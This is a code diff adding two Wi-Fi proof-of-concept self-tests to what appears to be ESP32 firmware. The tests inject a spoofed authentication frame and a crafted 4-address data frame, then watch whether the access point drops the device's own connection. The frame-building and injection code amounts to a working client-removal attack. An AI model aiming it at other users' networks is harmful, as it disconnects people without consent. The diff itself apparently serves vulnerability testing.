@@ -81,6 +81,12 @@ struct RxState {
     volatile uint16_t dataEtherType = 0;
 };
 
+struct VictimState {
+    volatile bool dropSeen = false;
+    volatile uint16_t dropReason = 0xffff;
+    volatile uint8_t dropSubtype = 0;
+};
+
 struct VariantResult {
     String label;
     bool txOk = false;
@@ -93,7 +99,9 @@ struct VariantResult {
 };
 
 RxState g_rx[STA_COUNT];
+VictimState g_victim;
 uint8_t g_targetBssid[6] = {};
+uint8_t g_victimMac[6] = {};
 
 void appendLe16(std::vector<uint8_t> &frame, uint16_t value) {
     frame.push_back(value & 0xff);
@@ -129,6 +137,13 @@ void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type) {
     const uint8_t *frame = pkt->payload;
     uint16_t len = pkt->rx_ctrl.sig_len;
     if (len < 26 || memcmp(frame + 10, g_targetBssid, 6) != 0) return;
+
+    if (type == WIFI_PKT_MGMT && (frame[0] == 0xc0 || frame[0] == 0xa0) &&
+        memcmp(frame + 4, g_victimMac, 6) == 0) {
+        g_victim.dropSubtype = frame[0];
+        g_victim.dropReason = frame[24] | (frame[25] << 8);
+        g_victim.dropSeen = true;
+    }
 
     int idx = staIndex(frame + 4);
     if (idx < 0) return;
@@ -187,9 +202,9 @@ std::vector<uint8_t> mgmtHeader(uint16_t frameControl, const std::vector<uint8_t
     return frame;
 }
 
-std::vector<uint8_t> buildAuth(const std::vector<uint8_t> &sta) {
+std::vector<uint8_t> buildAuth(const std::vector<uint8_t> &sta, uint16_t alg = 0) {
     std::vector<uint8_t> frame = mgmtHeader(0x00b0, sta, 1);
-    appendLe16(frame, 0);
+    appendLe16(frame, alg);
     appendLe16(frame, 1);
     appendLe16(frame, 0);
     return frame;
@@ -255,6 +270,30 @@ buildArpRequest(const std::vector<uint8_t> &sta, const IPAddress &senderIp, cons
 std::vector<uint8_t> buildEapolStart(const std::vector<uint8_t> &sta) {
     const uint8_t body[4] = {2, 1, 0, 0};
     return buildDataToAp(sta, g_targetBssid, ETYPE_EAPOL, body, sizeof(body), 8);
+}
+
+// PoC 08: one 4-address QoS data frame; addr4 = victim whose record is removed.
+std::vector<uint8_t> buildFourAddrFrame(const std::vector<uint8_t> &sta, const uint8_t *victim) {
+    const uint8_t body[] = {
+        0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8e, // LLC/SNAP + EAPOL ethertype
+        0x01, 0x01, 0x00, 0x00,
+        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x00, 0x00, 0x00, 0x00,
+        0x88, 0x8e,
+    };
+    std::vector<uint8_t> frame;
+    frame.reserve(64);
+    appendLe16(frame, 0x0388); // QoS data, ToDS|FromDS
+    appendLe16(frame, 0);
+    appendBytes(frame, g_targetBssid, sizeof(g_targetBssid));
+    appendBytes(frame, sta.data(), sta.size());
+    appendBytes(frame, g_targetBssid, sizeof(g_targetBssid));
+    appendLe16(frame, 0x1000); // seq
+    appendBytes(frame, victim, 6);
+    appendLe16(frame, 0); // QoS control
+    appendBytes(frame, body, sizeof(body));
+    return frame;
 }
 
 bool sendFrame(const std::vector<uint8_t> &frame) {
@@ -341,6 +380,26 @@ void stopRadio() {
     esp_wifi_set_promiscuous_rx_cb(nullptr);
     esp_wifi_stop();
     wifiDisconnect();
+}
+
+// Promiscuous RX + raw TX on top of the LIVE station connection.
+// Used by the self-victim removal tests, where tearing the connection
+// down would remove the victim before the test even starts.
+bool startConnectedRadio() {
+    wifi_promiscuous_filter_t filter = {};
+    filter.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+    esp_wifi_set_promiscuous_filter(&filter);
+    resetRx();
+    g_victim.dropSeen = false;
+    g_victim.dropReason = 0xffff;
+    g_victim.dropSubtype = 0;
+    esp_wifi_set_promiscuous_rx_cb(rxCallback);
+    return esp_wifi_set_promiscuous(true) == ESP_OK;
+}
+
+void stopConnectedRadio() {
+    esp_wifi_set_promiscuous(false);
+    esp_wifi_set_promiscuous_rx_cb(nullptr);
 }
 
 String statusText(bool seen, uint16_t status) {
@@ -580,6 +639,142 @@ void runDataTest(const TargetInfo &target) {
     area.show();
 }
 
+// ---- PoC 07/08, self-victim form: the only client removed is our own link ----
+
+String dropKind(uint8_t subtype) {
+    return subtype == 0xc0 ? "Deauthentication" : "Disassociation";
+}
+
+// After the injection, the AP only reveals the removed record when the victim
+// transmits; poke it with unprotected ToDS frames and watch for class 2/3
+// deauth/disassoc addressed to the victim.
+bool watchVictimDrop(const std::vector<uint8_t> &victimSta, uint32_t timeoutMs, bool &aborted) {
+    const uint8_t pokeBody[4] = {2, 1, 0, 0};
+    uint32_t start = millis();
+    uint32_t nextPoke = 0;
+    while (millis() - start < timeoutMs) {
+        if (g_victim.dropSeen || !WiFi.isConnected()) return true;
+        if (check(EscPress)) {
+            aborted = true;
+            return false;
+        }
+        if (millis() >= nextPoke) {
+            sendFrame(buildDataToAp(victimSta, g_targetBssid, ETYPE_EAPOL, pokeBody, sizeof(pokeBody), 0x30));
+            nextPoke = millis() + 700;
+        }
+        vTaskDelay(pdMS_TO_TICKS(10));
+    }
+    return g_victim.dropSeen || !WiFi.isConnected();
+}
+
+void showSelfTestReport(const String &title, const String &body) {
+    ScrollableTextArea area(title);
+    area.fromString(body);
+    area.show();
+}
+
+void runAuthRemovalTest(const TargetInfo &target) {
+    drawMainBorderWithTitle("MTPoC Auth Removal");
+    padprintln("Victim: this device's own link");
+    padprintln("SSID: " + target.ssid);
+    padprintln("ESC aborts");
+    Serial.println("[mtpoc] auth-removal self-test: starting (PoC 07)");
+
+    if (!WiFi.isConnected()) {
+        displayError("Connect to Wi-Fi first", true);
+        return;
+    }
+    WiFi.macAddress(g_victimMac);
+    std::vector<uint8_t> victim(g_victimMac, g_victimMac + 6);
+
+    if (!startConnectedRadio()) {
+        displayError("Promiscuous start failed", true);
+        return;
+    }
+
+    bool aborted = false;
+    // PoC 07, --alg 1: one Shared-Key Authentication frame with SA = victim.
+    sendFrame(buildAuth(victim, 1));
+    bool dropped = watchVictimDrop(victim, 6000, aborted);
+    stopConnectedRadio();
+
+    bool linkDown = !WiFi.isConnected();
+    String verdict;
+    if (aborted) verdict = "INCOMPLETE: aborted by user";
+    else if (g_victim.dropSeen)
+        verdict = "AFFECTED: AP answered victim frames with " + dropKind(g_victim.dropSubtype) +
+                  " reason=" + String(g_victim.dropReason);
+    else if (linkDown) verdict = "AFFECTED: own link dropped after spoofed auth";
+    else verdict = "NOT REPRODUCED: no deauth/disassoc towards victim";
+    Serial.println("[mtpoc] AUTH-REMOVAL VERDICT: " + verdict);
+
+    String report = "Auth-frame removal (PoC 07)\n\n";
+    report += "Victim (self): " + macToString(g_victimMac) + "\n";
+    report += "Frame: 1x Shared-Key auth, SA=victim\n";
+    report += "AP->victim drop seen: " + String(g_victim.dropSeen ? "yes" : "no");
+    if (g_victim.dropSeen) report += " (" + dropKind(g_victim.dropSubtype) + " reason " + String(g_victim.dropReason) + ")";
+    report += "\nOwn link lost: " + String(linkDown ? "yes" : "no") + "\n\n";
+    report += verdict + "\n";
+    if (linkDown) report += "\nReconnect needed to run more tests.\n";
+    showSelfTestReport("MTPoC removal", report);
+}
+
+void runFourAddrRemovalTest(const TargetInfo &target) {
+    drawMainBorderWithTitle("MTPoC 4Addr Removal");
+    padprintln("Victim: this device's own link");
+    padprintln("SSID: " + target.ssid);
+    padprintln("ESC aborts");
+    Serial.println("[mtpoc] 4addr-removal self-test: starting (PoC 08)");
+
+    if (!WiFi.isConnected()) {
+        displayError("Connect to Wi-Fi first", true);
+        return;
+    }
+    WiFi.macAddress(g_victimMac);
+    std::vector<uint8_t> victim(g_victimMac, g_victimMac + 6);
+    std::vector<uint8_t> sender = staAddress(DATA_STA_INDEX);
+
+    if (!startConnectedRadio()) {
+        displayError("Promiscuous start failed", true);
+        return;
+    }
+
+    DataTestResult assoc;
+    bool aborted = !assocViaBypass(target, assoc);
+
+    if (assoc.associated) {
+        g_victim.dropSeen = false;
+        g_victim.dropReason = 0xffff;
+        sendFrame(buildFourAddrFrame(sender, victim.data()));
+        Serial.println("[mtpoc] 4addr: injected, watching victim");
+        watchVictimDrop(victim, 6000, aborted);
+        sendFrame(buildDeauth(sender, 9));
+    } else {
+        Serial.println("[mtpoc] 4addr: bypass assoc refused, frame not sent");
+    }
+    stopConnectedRadio();
+
+    bool linkDown = !WiFi.isConnected();
+    String verdict;
+    if (aborted) verdict = "INCOMPLETE: aborted by user";
+    else if (!assoc.associated) verdict = "INCONCLUSIVE: bypass association refused";
+    else if (g_victim.dropSeen)
+        verdict = "AFFECTED: AP answered victim frames with " + dropKind(g_victim.dropSubtype) +
+                  " reason=" + String(g_victim.dropReason);
+    else if (linkDown) verdict = "AFFECTED: own link dropped after 4-address frame";
+    else verdict = "NOT REPRODUCED: keyless 4-address sender rejected/ignored";
+    Serial.println("[mtpoc] 4ADDR-REMOVAL VERDICT: " + verdict);
+
+    String report = "4-addr removal (PoC 08)\n\n";
+    report += "Victim (self): " + macToString(g_victimMac) + "\n";
+    report += "Sender STA: " + macToString(sender.data()) + " assoc=" + (assoc.associated ? "ok" : "refused") + "\n";
+    report += "AP->victim drop seen: " + String(g_victim.dropSeen ? "yes" : "no") + "\n";
+    report += "Own link lost: " + String(linkDown ? "yes" : "no") + "\n\n";
+    report += verdict + "\n";
+    if (linkDown) report += "\nReconnect needed to run more tests.\n";
+    showSelfTestReport("MTPoC removal", report);
+}
+
 } // namespace
 
 void mtpoc_menu() {
@@ -593,6 +788,8 @@ void mtpoc_menu() {
     options.clear();
     options.push_back({"Run Safe Audit", [&]() { runAudit(target); }});
     options.push_back({"Preauth Data Test", [&]() { runDataTest(target); }});
+    options.push_back({"Auth Removal Self", [&]() { runAuthRemovalTest(target); }});
+    options.push_back({"4Addr Removal Self", [&]() { runFourAddrRemovalTest(target); }});
     options.push_back({"Refresh Target", [&]() { mtpoc_menu(); }});
     options.push_back({"Back", [&]() { returnToMenu = true; }});
     loopOptions(options, MENU_TYPE_SUBMENU, "MTPoC");
